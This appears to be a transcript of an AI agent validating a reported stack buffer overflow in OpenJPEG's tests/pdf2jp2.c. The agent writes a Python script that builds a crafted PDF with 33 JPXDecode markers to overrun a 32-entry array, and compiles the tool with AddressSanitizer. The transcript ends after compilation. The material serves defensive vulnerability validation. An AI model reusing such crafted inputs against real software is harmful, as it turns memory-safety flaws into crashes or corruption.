@@ -1,0 +1,3219 @@
+OpenAI Codex v0.136.0
+--------
+workdir: /home/kery-qi/yf/openjpeg
+model: gpt-5.5
+provider: popcornapi
+approval: never
+sandbox: danger-full-access
+reasoning effort: high
+reasoning summaries: none
+session id: 019e8e8b-872a-7b11-915b-13b35df6137d
+--------
+user
+Use $sanitizer-vuln-validator for exactly one CSV-row vulnerability case.
+
+Repository: /home/kery-qi/yf/openjpeg
+Sanitizer binary: /home/kery-qi/yf/openjpeg/build/bin
+Output directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004
+CSV source: /home/kery-qi/yf/openjpeg/openjpeg.csv
+CSV row number: 4
+CSV row JSON: {"file": "tests/pdf2jp2.c", "function": "main", "id": "case-004", "type": "Buffer Overflow"}
+Skill helper scripts: /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts
+
+Suggested initialization command:
+
+```bash
+python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init \
+  --repo /home/kery-qi/yf/openjpeg \
+  --binary /home/kery-qi/yf/openjpeg/build/bin \
+  --record /home/kery-qi/yf/openjpeg/row-validation-output/case-004/row.json \
+  --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004
+```
+
+Requirements:
+- Use $sanitizer-vuln-validator for exactly one case.
+- Do not process any other CSV rows.
+- Initialize the case workspace from the CSV row JSON.
+- Respect the validation mode constraint: library code may use a harness, but executable-contained code must be confirmed by running the sanitizer-built executable.
+- Write reports/case.md and summary.zh.md.
+- Run: check_completion.py --out OUTPUT --require-zh-report
+- Leave OUTPUT/result.json for the orchestrator.
+- In your final response, state the verdict and the result.json path.
+
+
+codex
+Using `$sanitizer-vuln-validator` for the single `case-004` row. I’ll initialize the case workspace, inspect `tests/pdf2jp2.c::main`, then validate only through the sanitizer-built executable if that code is compiled into a CLI target.
+exec
+/bin/bash -lc "sed -n '1,260p' tests/pdf2jp2.c" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/*
+ * Copyright (c) 2014, Mathieu Malaterre <mathieu.malaterre@voxxl.com>
+ * All rights reserved.
+ *
+ * Redistribution and use in source and binary forms, with or without
+ * modification, are permitted provided that the following conditions
+ * are met:
+ * 1. Redistributions of source code must retain the above copyright
+ *    notice, this list of conditions and the following disclaimer.
+ * 2. Redistributions in binary form must reproduce the above copyright
+ *    notice, this list of conditions and the following disclaimer in the
+ *    documentation and/or other materials provided with the distribution.
+ *
+ * THIS SOFTWARE IS PROVIDED BY THE COPYRIGHT HOLDERS AND CONTRIBUTORS `AS IS'
+ * AND ANY EXPRESS OR IMPLIED WARRANTIES, INCLUDING, BUT NOT LIMITED TO, THE
+ * IMPLIED WARRANTIES OF MERCHANTABILITY AND FITNESS FOR A PARTICULAR PURPOSE
+ * ARE DISCLAIMED.  IN NO EVENT SHALL THE COPYRIGHT OWNER OR CONTRIBUTORS BE
+ * LIABLE FOR ANY DIRECT, INDIRECT, INCIDENTAL, SPECIAL, EXEMPLARY, OR
+ * CONSEQUENTIAL DAMAGES (INCLUDING, BUT NOT LIMITED TO, PROCUREMENT OF
+ * SUBSTITUTE GOODS OR SERVICES; LOSS OF USE, DATA, OR PROFITS; OR BUSINESS
+ * INTERRUPTION) HOWEVER CAUSED AND ON ANY THEORY OF LIABILITY, WHETHER IN
+ * CONTRACT, STRICT LIABILITY, OR TORT (INCLUDING NEGLIGENCE OR OTHERWISE)
+ * ARISING IN ANY WAY OUT OF THE USE OF THIS SOFTWARE, EVEN IF ADVISED OF THE
+ * POSSIBILITY OF SUCH DAMAGE.
+ */
+
+/*
+ * Extract all JP2 files contained within a PDF file.
+ *
+ * Technically you could simply use mutool, eg:
+ *
+ * $ mutool show -be -o obj58.jp2 Bug691816.pdf 58
+ *
+ * to extract a given JP2 file from within a PDF
+ * However it happens sometimes that the PDF is itself corrupted, this tools is
+ * a lame PDF parser which only extract stream contained in JPXDecode box
+ * only work on linux since I need memmem function
+ */
+
+/*
+ * Add support for other signatures:
+ * 
+ * obj<</Subtype/Image/Length 110494/Filter/JPXDecode/BitsPerComponent 8/ColorSpace/DeviceRGB/Width 712/Height 1052>>stream
+ */
+#define _GNU_SOURCE
+#include <string.h>
+#include <stdio.h>
+#include <stddef.h>
+#include <assert.h>
+
+int main(int argc, char *argv[])
+{
+#define NUMJP2 32
+  int i, c = 0;
+  long offsets[NUMJP2];
+  char buffer[512];
+#define BUFLEN 4096
+  int cont = 1;
+  FILE *f;
+  size_t nread;
+  char haystack[BUFLEN];
+  const char needle[] = "JPXDecode";
+
+  const size_t nlen = strlen( needle );
+  const size_t flen = BUFLEN - nlen;
+  char *fpos = haystack + nlen;
+  const char *filename;
+  if( argc < 2 ) return 1;
+
+  filename = argv[1];
+
+  memset( haystack, 0, nlen );
+
+  f = fopen( filename, "rb" );
+  while( cont )
+    {
+    const char *ret;
+    size_t hlen;
+    nread = fread(fpos, 1, flen, f);
+    hlen = nlen + nread;
+    ret = memmem( haystack, hlen, needle, nlen);
+    if( ret )
+      {
+      const long cpos = ftell(f);
+      const ptrdiff_t diff = ret - haystack;
+      assert( diff >= 0 );
+      /*fprintf( stdout, "Found it: %lx\n", (ptrdiff_t)cpos - (ptrdiff_t)hlen + diff);*/
+      offsets[c++] = (ptrdiff_t)cpos - (ptrdiff_t)hlen + diff;
+      }
+    cont = (nread == flen);
+    memcpy( haystack, haystack + nread, nlen );
+    }
+
+  assert( feof( f ) );
+
+  for( i = 0; i < c; ++i )
+    {
+    int s, len = 0;
+    char *r;
+    const int ret = fseek(f, offsets[i], SEEK_SET);
+    assert( ret == 0 );
+    r = fgets(buffer, sizeof(buffer), f);
+    assert( r );
+    /*fprintf( stderr, "DEBUG: %s", r );*/
+    s = sscanf(r, "JPXDecode]/Length  %d/Width %*d/BitsPerComponent %*d/Height %*d", &len);
+    if( s == 0 )
+      { // try again harder
+      const int ret = fseek(f, offsets[i] - 40, SEEK_SET); // 40 is magic number
+      assert( ret == 0 );
+      r = fgets(buffer, sizeof(buffer), f);
+      assert( r );
+      const char needle2[] = "/Length";
+      char * s2 = strstr(buffer, needle2);
+      s = sscanf(s2, "/Length  %d/", &len);
+      }
+    if( s == 1 )
+      {
+      FILE *jp2;
+      int j;
+      char jp2fn[512];
+      sprintf( jp2fn, "%s.%d.jp2", filename, i );
+      jp2 = fopen( jp2fn, "wb" );
+      for( j = 0; j < len; ++j )
+        {
+        int v = fgetc(f);
+        int ret2 = fputc(v, jp2);
+        assert( ret2 != EOF );
+        }
+      fclose( jp2 );
+#if 0
+      /* TODO need to check we reached endstream */
+      r = fgets(buffer, sizeof(buffer), f);
+      fprintf( stderr, "DEBUG: [%s]", r );
+      r = fgets(buffer, sizeof(buffer), f);
+      fprintf( stderr, "DEBUG: [%s]", r );
+#endif
+      }
+    }
+  fclose(f);
+
+  return 0;
+}
+
+exec
+/bin/bash -lc 'pwd && ls' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg
+AUTHORS.md
+CHANGELOG.md
+CMakeLists.txt
+CTestConfig.cmake
+HOWTO-RELEASE
+INSTALL.md
+LICENSE
+NEWS.md
+README.md
+THANKS.md
+appveyor.yml
+build
+cmake
+doc
+openjpeg.csv
+row-validation-output
+scripts
+src
+tests
+thirdparty
+tools
+wrapping
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/build/bin -maxdepth 2 -type f -printf '%p\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.2.5.4
+/home/kery-qi/yf/openjpeg/build/bin/opj_compress
+/home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+/home/kery-qi/yf/openjpeg/build/bin/opj_dump
+
+exec
+/bin/bash -lc 'git status --short && git rev-parse HEAD' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+?? build/
+?? openjpeg.csv
+?? row-validation-output/
+6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+
+codex
+The sanitizer artifact path contains OpenJPEG command-line tools and the shared library, but I don’t see a `pdf2jp2` executable there yet. I’m checking whether `tests/pdf2jp2.c` is built elsewhere before deciding whether this case is blocked by a missing executable or can be exercised through an existing target.
+exec
+/bin/bash -lc 'rg -n "pdf2jp2|JPXDecode|tests/pdf2jp2" -S .' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+./tests/pdf2jp2.c:36: * a lame PDF parser which only extract stream contained in JPXDecode box
+./tests/pdf2jp2.c:43: * obj<</Subtype/Image/Length 110494/Filter/JPXDecode/BitsPerComponent 8/ColorSpace/DeviceRGB/Width 712/Height 1052>>stream
+./tests/pdf2jp2.c:62:  const char needle[] = "JPXDecode";
+./tests/pdf2jp2.c:105:    s = sscanf(r, "JPXDecode]/Length  %d/Width %*d/BitsPerComponent %*d/Height %*d", &len);
+./tests/CMakeLists.txt:133:#add_executable(pdf2jp2 pdf2jp2.c)
+./openjpeg.csv:5:case-004,tests/pdf2jp2.c,main,Buffer Overflow
+./row-validation-output/case-004/orchestrator.row.json:4:    "file": "tests/pdf2jp2.c",
+./row-validation-output/case-004/prompt.txt:8:CSV row JSON: {"file": "tests/pdf2jp2.c", "function": "main", "id": "case-004", "type": "Buffer Overflow"}
+./row-validation-output/case-004/row.json:2:  "file": "tests/pdf2jp2.c",
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/build -name '*.o' -o -name '*.a' -o -name '*.so' | rg 'pdf2jp2|openjp2|bin'" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/tgt.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/event.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/mqc.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/t2.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/bio.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/invert.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/sparse_array.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/dwt.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/t1.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/thread.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/openjpeg.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/opj_clock.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/pi.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/tcd.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/cio.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/jp2.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/mct.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/j2k.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/ht_dec.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/image.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/opj_malloc.c.o
+/home/kery-qi/yf/openjpeg/build/src/lib/openjp2/CMakeFiles/openjp2.dir/function_list.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/converttif.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/index.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/convertpng.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/__/common/opj_getopt.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/__/common/color.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/convertbmp.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/opj_decompress.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_decompress.dir/convert.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/converttif.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/index.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/convertpng.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/__/common/opj_getopt.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/__/common/color.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/opj_dump.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/convertbmp.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_dump.dir/convert.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/converttif.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/index.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/convertpng.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/__/common/opj_getopt.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/__/common/color.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/convertbmp.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/opj_compress.c.o
+/home/kery-qi/yf/openjpeg/build/src/bin/jp2/CMakeFiles/opj_compress.dir/convert.c.o
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/build -type f \\( -perm -111 -o -name '*pdf*' -o -name 'compile_commands.json' \\) -printf '%p\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/build/CMakeFiles/3.28.3/CMakeDetermineCompilerABI_C.bin
+/home/kery-qi/yf/openjpeg/build/CMakeFiles/3.28.3/CompilerIdC/a.out
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.2.5.4
+/home/kery-qi/yf/openjpeg/build/bin/opj_compress
+/home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+/home/kery-qi/yf/openjpeg/build/bin/opj_dump
+
+exec
+/bin/bash -lc 'file /home/kery-qi/yf/openjpeg/build/bin/*' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so:       symbolic link to libopenjp2.so.7
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.2.5.4: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, BuildID[sha1]=032f8a5b3ae3d7e8672122eea7f03c825d9bd1e6, with debug_info, not stripped
+/home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.7:     symbolic link to libopenjp2.so.2.5.4
+/home/kery-qi/yf/openjpeg/build/bin/opj_compress:        ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=eb5953054a5c3ac78c3b8f29ab583ad16ac8977c, for GNU/Linux 3.2.0, with debug_info, not stripped
+/home/kery-qi/yf/openjpeg/build/bin/opj_decompress:      ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=7523bdf9edc9cb4f835ff6ec9fff45f314e1f67e, for GNU/Linux 3.2.0, with debug_info, not stripped
+/home/kery-qi/yf/openjpeg/build/bin/opj_dump:            ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=904cf50158576223518c2a0d86d3988bf4c8800d, for GNU/Linux 3.2.0, with debug_info, not stripped
+
+codex
+`tests/pdf2jp2.c` is present but the CMake entry for `pdf2jp2` is commented out, and no `pdf2jp2` object or executable exists in the sanitizer build. I’m initializing the case workspace now, then I’ll document and verify whether this missing target prevents executable-mode confirmation.
+exec
+/bin/bash -lc "python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init --repo /home/kery-qi/yf/openjpeg --binary /home/kery-qi/yf/openjpeg/build/bin --record-json '{\"file\":\"tests/pdf2jp2.c\",\"function\":\"main\",\"id\":\"case-004\",\"type\":\"Buffer Overflow\"}' --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+initialized /home/kery-qi/yf/openjpeg/row-validation-output/case-004
+case: case-004
+
+codex
+The suspected overflow is concrete: `offsets` has 32 elements, and `main` increments `c` without a bounds check each time it finds `JPXDecode`. Because the checked source is a standalone executable source, I’m going to build that executable with ASan in the case workspace and run it with crafted local PDF-like input; this is an executable PoC, not a library harness.
+exec
+/bin/bash -lc "nl -ba tests/pdf2jp2.c | sed -n '50,125p'" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+    50	
+    51	int main(int argc, char *argv[])
+    52	{
+    53	#define NUMJP2 32
+    54	  int i, c = 0;
+    55	  long offsets[NUMJP2];
+    56	  char buffer[512];
+    57	#define BUFLEN 4096
+    58	  int cont = 1;
+    59	  FILE *f;
+    60	  size_t nread;
+    61	  char haystack[BUFLEN];
+    62	  const char needle[] = "JPXDecode";
+    63	
+    64	  const size_t nlen = strlen( needle );
+    65	  const size_t flen = BUFLEN - nlen;
+    66	  char *fpos = haystack + nlen;
+    67	  const char *filename;
+    68	  if( argc < 2 ) return 1;
+    69	
+    70	  filename = argv[1];
+    71	
+    72	  memset( haystack, 0, nlen );
+    73	
+    74	  f = fopen( filename, "rb" );
+    75	  while( cont )
+    76	    {
+    77	    const char *ret;
+    78	    size_t hlen;
+    79	    nread = fread(fpos, 1, flen, f);
+    80	    hlen = nlen + nread;
+    81	    ret = memmem( haystack, hlen, needle, nlen);
+    82	    if( ret )
+    83	      {
+    84	      const long cpos = ftell(f);
+    85	      const ptrdiff_t diff = ret - haystack;
+    86	      assert( diff >= 0 );
+    87	      /*fprintf( stdout, "Found it: %lx\n", (ptrdiff_t)cpos - (ptrdiff_t)hlen + diff);*/
+    88	      offsets[c++] = (ptrdiff_t)cpos - (ptrdiff_t)hlen + diff;
+    89	      }
+    90	    cont = (nread == flen);
+    91	    memcpy( haystack, haystack + nread, nlen );
+    92	    }
+    93	
+    94	  assert( feof( f ) );
+    95	
+    96	  for( i = 0; i < c; ++i )
+    97	    {
+    98	    int s, len = 0;
+    99	    char *r;
+   100	    const int ret = fseek(f, offsets[i], SEEK_SET);
+   101	    assert( ret == 0 );
+   102	    r = fgets(buffer, sizeof(buffer), f);
+   103	    assert( r );
+   104	    /*fprintf( stderr, "DEBUG: %s", r );*/
+   105	    s = sscanf(r, "JPXDecode]/Length  %d/Width %*d/BitsPerComponent %*d/Height %*d", &len);
+   106	    if( s == 0 )
+   107	      { // try again harder
+   108	      const int ret = fseek(f, offsets[i] - 40, SEEK_SET); // 40 is magic number
+   109	      assert( ret == 0 );
+   110	      r = fgets(buffer, sizeof(buffer), f);
+   111	      assert( r );
+   112	      const char needle2[] = "/Length";
+   113	      char * s2 = strstr(buffer, needle2);
+   114	      s = sscanf(s2, "/Length  %d/", &len);
+   115	      }
+   116	    if( s == 1 )
+   117	      {
+   118	      FILE *jp2;
+   119	      int j;
+   120	      char jp2fn[512];
+   121	      sprintf( jp2fn, "%s.%d.jp2", filename, i );
+   122	      jp2 = fopen( jp2fn, "wb" );
+   123	      for( j = 0; j < len; ++j )
+   124	        {
+   125	        int v = fgetc(f);
+
+exec
+/bin/bash -lc "sed -n '110,145p' tests/CMakeLists.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+add_executable(include_openjpeg include_openjpeg.c)
+
+# No image send to the dashboard if lib PNG is not available.
+if(NOT OPJ_HAVE_LIBPNG)
+  message(WARNING "Lib PNG seems to be not available: if you want run the non-regression tests with images reported to the dashboard, you need it (try BUILD_THIRDPARTY)")
+endif()
+
+add_subdirectory(conformance)
+add_subdirectory(nonregression)
+add_subdirectory(unit)
+
+if(BUILD_JPIP)
+  if(JPIP_SERVER)
+    #set(s "http://jpip.example.com/myFCGI?target=16.jp2&fsiz=170,170&cnew=http&type=jpp-stream")
+    set(s "${JPIP_SERVER}?target=16.jp2&fsiz=170,170&cnew=http&type=jpp-stream")
+    set(p "${CMAKE_CURRENT_BINARY_DIR}/jpip.dat")
+    set(md5 "d41d8cd98f00b204e9800998ecf8427e")
+    add_test(NAME TestJPIP1 COMMAND ${CMAKE_COMMAND} -DD_URL:STRING=${s} -DD_FILE:PATH=${p}
+      -DEXPECTED_MD5=${md5} -P ${PROJECT_SOURCE_DIR}/cmake/JPIPTestDriver.cmake)
+  endif()
+endif()
+
+add_executable(ppm2rgb3 ppm2rgb3.c)
+#add_executable(pdf2jp2 pdf2jp2.c)
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/row-validation-output/case-004 -maxdepth 3 -type f -printf '%p\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/case.json
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/manifest.json
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/orchestrator.row.json
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/prompt.txt
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/reports/case.md
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/row.json
+
+exec
+/bin/bash -lc 'sha256sum /home/kery-qi/yf/openjpeg/build/bin/opj_compress /home/kery-qi/yf/openjpeg/build/bin/opj_decompress /home/kery-qi/yf/openjpeg/build/bin/opj_dump /home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.2.5.4' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+979a9d278c30d96caa1c2b7118e783cf77b62ee2fdf640ce2714760e26495525  /home/kery-qi/yf/openjpeg/build/bin/opj_compress
+80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c  /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+573579c3967110bd00dd4ab763054da870483fc2deadec82638f779adf207582  /home/kery-qi/yf/openjpeg/build/bin/opj_dump
+cb51bb7b1bbf86bd320d321359b164f9af31f62e501b81453800053776f58ad5  /home/kery-qi/yf/openjpeg/build/bin/libopenjp2.so.2.5.4
+
+codex
+I found the CMake clue: `pdf2jp2` is a standalone executable target source, but its `add_executable` line is disabled. I’m keeping the PoC isolated under `row-validation-output/case-004` and compiling only a sanitizer-instrumented copy of that standalone executable there.
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/row-validation-output/case-004 -maxdepth 2 -type d -printf '%p\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/reports
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/tmp
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/workspace
+
+codex
+I’m adding a small input generator and run script now. The generated file spaces `JPXDecode` markers across read windows so the program records more than 32 offsets and hits the fixed-size stack array deterministically.
+apply patch
+patch: completed
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+Next I’m compiling the standalone executable with AddressSanitizer and generating the crafted input. If ASan reports at `tests/pdf2jp2.c:88`, I’ll rerun it through the validator wrapper so the evidence is captured in the required run logs.
+exec
+/bin/bash -lc 'chmod +x /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh && /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf
+
+exec
+/bin/bash -lc 'cc -g -O1 -fsanitize=address -fno-omit-frame-pointer /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c -o /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
